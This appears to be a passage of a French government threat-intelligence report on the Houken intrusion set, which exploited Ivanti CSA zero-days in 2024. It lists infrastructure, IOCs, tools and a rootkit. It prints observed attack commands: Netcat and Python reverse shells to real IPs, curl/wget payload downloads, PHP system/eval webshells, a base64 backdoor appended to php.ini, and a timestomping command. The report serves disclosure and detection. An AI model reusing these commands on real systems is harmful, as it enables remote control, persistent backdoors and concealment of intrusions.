@@ -1,0 +1,365 @@
+3 INTRODUCING HOUKEN
+The Houken intrusion set was defined to describe the opportunistic exploitation of the critical
+vulnerabilities, listed in 2.1, as zero-days in September 2024. The exploitation’s main purpose
+was likely to obtain initial accesses. In some cases, successful discovery activities and lateral
+movements, including compromise of F5 BIG-IP devices, allowed Houken operators to gather
+additional credentials and deploy further persistence mechanisms.
+
+
+3.1 Attack infrastructure
+The attack infrastructure of the Houken intrusion set was composed of diverse elements, in-
+cluding IP addresses from:
+
+   • popular and publicly accessible anonymisation services;
+
+   • dedicated servers;
+
+   • Internet service providers (ISPs);
+
+   • Cloud service providers.
+
+
+3.1.1 The use of anonymisation services
+In a plausible effort to conceal the origin of their malicious activities, operators of the Houken
+intrusion set leveraged popular anonymisation services. In a limited number of cases, Tor exit
+nodes were observed. Commercial VPN services, such as NordVPN or ExpressVPN, were also
+employed by the attacker to compromise vulnerable Ivanti CSA instances:
+
+
+                          Table 1: List of commercial VPN services
+                                   observed.
+                           Commercial VPN service        Occurrences
+                                  ExpressVPN                   6
+                                   NordVPN                     4
+                                  Proton VPN                   4
+                             Deeper Network VPN                2
+                                 Surfshark VPN                 1
+                                     IVPN                      1
+
+
+Most of the interactions with PHP webshells deployed on compromised appliances also origi-
+nated from notorious VPN services. Furthermore, the operators of the intrusion set appeared
+to have used the same NordVPN session to compromise two victims: one NordVPN IP address
+was observed in two incidents handled by ANSSI on September 14, 2024.
+
+
+
+
+                                              5/22
+                                                                                          TLP:CLEAR
+                                                                                          PAP:CLEAR
+                                                                                         TLP:CLEAR
+                                                                                         PAP:CLEAR
+
+
+
+3.1.2 Dedicated servers set-up
+Dedicated servers, mainly virtual private servers (VPS) hosted by HOSTHATCH2 , were part of
+the attack infrastructure of the Houken intrusion set. In addition to their use for vulnerability
+exploitation attempts, some VPS were also configured as command and control (C2) servers
+for specific tools deployed within victims’ environments. For instance, 107.173.111.26 and
+195.133.52.87, respectively VPS hosted by ColoCrossing3 and JVPS.hosting4 , were set up as
+C2 servers for two GOREVERSE payloads found in distinct incidents (see 3.2.1). Over time,
+both IP addresses have exposed TLS certificates related to this publicly available reverse shell
+backdoor.
+In order to create basic reverse shells, some dedicated servers were contacted through Netcat
+or a TCP socket created with Python.
+/bin/nc 45.33.101.53 443 -e /bin/bash
+Listing 1: Example of a reverse shell established with 45.33.101.53 over port 443/TCP using
+Netcat.
+
+sudo /bin/python -c import socket,subprocess,os;s=socket.socket(socket.
+   AF_INET,socket.SOCK_STREAM);s.connect(("156.234.193.18",443));os.dup2(s
+   .fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess
+   .call(["/bin/bash","-i"]);
+Listing 2: Example of a reverse shell established with 156.234.193.18 over port 443/TCP using
+Python.
+
+Some controlled servers were also configured to host additional tools. These tools might have
+been downloaded by the attacker from compromised equipment.
+curl hxxp[:]//198.98.54.209/a.sh -o /dev/shm/a.sh
+sudo wget -O /tmp/c.tar.gz 156.234.193.18:9999/c.tar.gz
+Listing 3: Example of bash commands executed to download supplementary tools (URL has
+been defanged).
+
+The attacker also tried to connect to VPS using SSH.
+ssh root@134.195.90.71 -p 23
+              Listing 4: Example of a connection attempt to a VPS through SSH.
+
+
+
+3.1.3 Malicious activities from residential or mobile IP addresses
+Interestingly, some of the attacker’s malicious network activities originated from residential or
+mobile IP addresses:
+  2
+    https://hosthatch.com/
+  3
+    https://www.colocrossing.com/
+  4
+    https://jvps.hosting/
+
+
+
+
+                                             6/22
+                                                                                         TLP:CLEAR
+                                                                                         PAP:CLEAR
+                                                                                        TLP:CLEAR
+                                                                                        PAP:CLEAR
+
+
+                                 Table 2: List of ISPs observed.
+                               ISP                       Localisation   Occurrences
+                        China Unicom                         CN              5
+             Muscatine Power and Water (MPW)                 US              1
+             China Telecom Corporation Limited               CN              1
+                           Comcast                           US              1
+                              MTS                            RU              1
+                     M/s. Rainbow D Net                      BD              1
+                            RailTel                          IN              1
+                              Airtel                         IN              1
+
+
+Beware, the use of residential proxy provider services could lead to the observation of ISPs’ IP
+addresses.
+
+
+3.1.4 Reusing infrastructure
+During the September 2024 Ivanti CSA vulnerabilities exploitation campaign, the Houken in-
+trusion set was identifiable through network artifacts. ANSSI’s incidents response and public
+reports revealed that the same IP addresses had been used to reach the network of different
+victims:
+
+                           Table 3: Example of IP addresses reuse.
+                     IP address            Public report          Occurrences
+                     23.236.66.97      CISA [3], FORTINET [2]           3
+                    134.195.90.71             CISA [3]                  2
+                    64.176.49.160             CISA [3]                  2
+                   156.234.193.18      CISA [3], FORTINET [2]           1
+
+
+3.2 Tooling
+On the victims’ network of the September 2024 campaign, Houken operators used multiple types
+of tool:
+
+   • numerous open-source tools available on GitHub - including webshells, mostly crafted by
+     Chinese-speaking developers;
+   • handcrafted webshells;
+   • a kernel module and a user-space binary acting as a rootkit.
+
+
+3.2.1 Publicly available offensive tools
+While investigating the compromises, ANSSI noticed the significant leveraging of tools publicly
+available on GitHub (see Appendix A.3 for a full list).
+
+                                               7/22
+                                                                                        TLP:CLEAR
+                                                                                        PAP:CLEAR
+                                                                                                        TLP:CLEAR
+                                                                                                        PAP:CLEAR
+
+
+
+On some of the compromised Ivanti CSA appliances investigated, webshells related to the open-
+source tool Neo-reGeorg5 or generated via the Behinder (“Ice Scorpion”)6 webshell framework
+were found.
+To ensure persistence after lateral movements, Houken operators notably deployed the follow-
+ing GOREVERSE7 payloads:
+
+
+                            Table 4: List of GOREVERSE payloads found.
+          Filename                             SHA1                                       C2
+             init        ebe6068e2161fe359a63007f9febea00399d7ef3                107.173.111.26:443
+             linw       0fdfa56e6edfe46c1e4aa8d61d6e51eb6c9a2911                  195.133.52.87:80
+
+
+The first sample listed above is described by SENTINELLABS in a blogpost published in June
+2025 [9].
+In one case, the attacker uploaded on an internet-facing Microsoft Exchange Server a file named
+OutlookEN.aspx.
+
+
+
+                                     Table 5: OutlookEN.aspx SHA1.
+                      Filename                                  SHA1
+                    OutlookEN.aspx       93826ee6939d6a539f56fb8fd5f90adc088f6531
+
+
+As explained by SYNACKTIV in their blogpost regarding the attack campaign, OutlookEN.aspx
+corresponds to the HTTP proxy tunnel tool called suo5 [10]. The OutlookEN.aspx sample in-
+vestigated by ANSSI corresponds to the default suo5 remote script dedicated to web servers
+running the ASP.NET framework8 . As with other suo5 remote scripts available on GitHub,
+OutlookEN.aspx was expecting the following unusual User-Agent:
+
+                         Listing 5: User-Agent expected by OutlookEN.aspx.
+Mozilla/5.0 (Linux; Android 6.0; Nexus 5 Build/MRA58N) AppleWebKit/537.36
+   (KHTML, like Gecko) Chrome/109.1.2.3
+
+   5
+     https://github.com/L-codes/Neo-reGeorg
+   6
+     https://github.com/rebeyond/Behinder. As mentioned by HarfangLab’s Cyber Threat Research Team in
+their publication about this attack campaign, extracted versions of Behinder can be found on GitHub (e.g., https:
+//github.com/safe6Sec/ShellManageTool/blob/master/BehinderClientSource/server/shell.php and
+https://github.com/zhaoyumi/WeaverExploit_All/blob/main/shell.php) [4].
+   7
+     GOREVERSE is the name given by Google Threat Intelligence Group to a reverse shell backdoor written in
+GoLang. This tool is publicly available on GitHub: https://github.com/NHAS/reverse_ssh [8].
+   8
+     https://github.com/zema1/suo5/blob/main/assets/.net/suo5.aspx
+
+
+
+
+                                                     8/22
+                                                                                                        TLP:CLEAR
+                                                                                                        PAP:CLEAR
+                                                                                                        TLP:CLEAR
+                                                                                                        PAP:CLEAR
+
+
+
+   OutlookEN.aspx
+
+   The filename OutlookEN.aspx is uncommon. It was mostly used in 2021 by Hafnium (re-
+   named Silk Typhoon by MICROSOFT) operators to deploy the ChinaChopper webshell
+   on Microsoft Exchange Server instances compromised through the ProxyLogon exploit
+   chain (linked to the vulnerability CVE-2021-26855) [11]. While rare, the use of the Out-
+   lookEN.aspx filename is not evidence enough to link Houken to the Hafnium intrusion
+   set.
+
+Using the command-line tools curl and ping, Houken operators attempted to connect to do-
+main names related to out-of-band application security testing (OAST) tools9 such as Eyes.sh10
+or Interactsh11 .
+
+
+                      Table 6: List of OAST services domain names observed.
+                               Domain                                 Seen on           OAST tool
+                        t2.oyr2ohrm.eyes.sh                         2024-09-09             Eyes.sh
+       diz13fxc4xv3rouku4iso0w8gzm3azyo.oastify.com                 2024-09-11      Burp Collaborator
+      cm207e1b8wz2vnyjy3mrsz07kyq1eu2j.oastify.com                  2024-09-11      Burp Collaborator
+      pa3bmjfpxky9epvjrem9oe8njep5da1z.oastify.com                  2024-09-11      Burp Collaborator
+        exf0982ek9ly1ei8e39yb3vc63cu0uoj.oastify.com                2024-09-11      Burp Collaborator
+       pqjb2jvpdke9upbj7e294eonze55t4ht.oastify.com                 2024-09-11      Burp Collaborator
+       knb6zeskafb4rk8e49z419liw920quej.oastify.com                 2024-09-11      Burp Collaborator
+        crn441nrg951c04tvl9063tumw7d181s3.oast.fun                  2024-09-21           Interactsh
+        crn441nrg951c04tvl90fkpd9qx1h9kpd.oast.fun                  2024-09-21           Interactsh
+       cs338e7rg955i1bu8v4gbf15njixdj79r.oast.online                2024-10-09           Interactsh
+       cs338e7rg955i1bu8v4gbey9x13b55rt5.oast.online                2024-10-10           Interactsh
+       cs338e7rg955i1bu8v4g4pc1st3zgnijs.oast.online                2024-10-11           Interactsh
+
+
+CISA also noticed connection attempts to subdomains of oyr2ohrm.eyes.sh, which is exclusive
+to a single user of Eyes.sh [3].
+
+
+3.2.2 The creation of PHP webshells
+Several PHP webshells were created by exploiting vulnerabilities on the compromised Ivanti
+CSA instances12 . Common straightforward webshells were found, often with the same filename
+on the same path.
+        Listing 6: Command line executed using CVE-2024-9380 to create /rc/help.php.
+echo "<?php system('/bin/sudo '. @\$_REQUEST['a']);" > /opt/landesk/broker
+   /webroot/rc/help.php
+   9
+     OAST tools particularly provide an efficient way to confirm that outbound requests are permitted from a vul-
+nerable system.
+  10
+     https://github.com/lijiejie/eyes.sh
+  11
+     https://github.com/projectdiscovery/interactsh
+  12
+     See Appendix A.4 for a full list of webshells.
+
+
+                                                     9/22
+                                                                                                        TLP:CLEAR
+                                                                                                        PAP:CLEAR
+                                                                                        TLP:CLEAR
+                                                                                        PAP:CLEAR
+
+
+
+Most of the common basic PHP webshells are similar to the previously introduced webshells
+/rc/help.php (e.g., /client/rcc.php and/gsb/help.php). For a few of them, the expected PHP
+request variable name differs.
+
+                               Listing 7: Content of /gsb/hsh.php.
+<?php system('/bin/sudo '. @$_REQUEST['jhc']);
+
+Moreover, as previously mentioned (see 3.2.1), some webshells relate to publicly available web-
+shells. For instance, /gsb/client.php is a webshell related to the open-source tool Neo-reGeorg,
+whereas /client/LDSupport.php was likely generated using the Behinder (“Ice Scorpion”) web-
+shell framework.
+Surprisingly, and in a plausible effort for discretion, Houken operators might have altered web-
+shells file time attributes:
+
+Listing 8: Command line executed using CVE-2024-9380 to modify file time attribute of /gs-
+b/rss.php after creating it.
+echo "<?php system('/bin/sudo '. @\$_REQUEST['a']);" > /opt/landesk/broker
+   /webroot/gsb/rss.php;sudo touch -m -d '2021-06-15 22:48:51' /opt/
+   landesk/broker/webroot/gsb/rss.php;
+
+
+
+3.2.3 The modification of legitimate PHP scripts
+In addition, intrusion set operators appended PHP code to legitimate resources in order to add
+webshell capabilities. For instance, code was added to /etc/php.ini to allow the attacker to
+execute the content of the PHP request variable justatest, no matter which page was contacted:
+
+                          Listing 9: Code appended to /etc/php.ini.
+allow_url_include = On
+auto_prepend_file = "data:;base64,
+   PD9waHAgQGV2YWwoJF9SRVFVRVNUW2p1c3RhdGVzdF0pOyA/Pg=="
+
+   Listing 10: PD9waHAgQGV2YWwoJF9SRVFVRVNUW2p1c3RhdGVzdF0pOyA/Pg== Base64 decoded.
+<?php @eval($_REQUEST[justatest]); ?>
+
+In another incident, Houken operators modified the content of /client/index.php and /gs-
+b/style.php PHP scripts to append the following code:
+
+           Listing 11: PHP code added to /client/index.php and /gsb/style.php.
+eval($_POST["mbd0w6ld1aq2g877oe1xpbscfskld55d"]);
+
+
+
+3.2.4 Rootkit
+In one incident targeting an entity of the French defense sector, Houken operators deployed
+a previously unobserved rootkit on an internet-facing Ivanti CSA appliance. This rootkit was
+publicly described by the FortiGuard Labs Threat Research from FORTINET [2, 12]. It is com-
+posed of a kernel module (sysinitd.ko) and a user-space executable file (sysinitd) installed on
+the targeted device through the execution of a shell script: install.sh.
+
+
+
+
+                                             10/22
+                                                                                        TLP:CLEAR
+                                                                                        PAP:CLEAR
+                                                                                                 TLP:CLEAR
+                                                                                                 PAP:CLEAR
+
+
+
+By hijacking inbound TCP traffic over all ports, and invoking shells, sysinitd.ko and sysinitd
+allow the remote execution of any command with root privileges. This rootkit includes an in-
+teresting process manager illustrating the relatively good level of sophistication and the effec-
+tiveness of this additional persistence mechanism.
+Two YARA rules in appendices can help to detect this rootkit (see A.5).
+
+
+                                  Table 7: Rootkit elements SHA1.
+                    Filename                             SHA1
+                   sysinitd.ko    c8282e5909e756db15159787fb4e86e6641c6e8e
+                     sysinitd      6b3a4feb5efe7ad96441667f7b013b1fd93dadca
+
+
+Comment: a rootkit enables strong persistence on the victim’s network. Given the nature of this intrusion
+set (see 4.2), the use of such malware might indicate that the target is considered as valuable for the
+attacker. Given its technical characteristics (TCP hijacking), this rootkit might only be used to obtain
+persistence on direct internet-facing edge devices.
+
+
+
+
+                                                 11/22
+                                                                                                 TLP:CLEAR
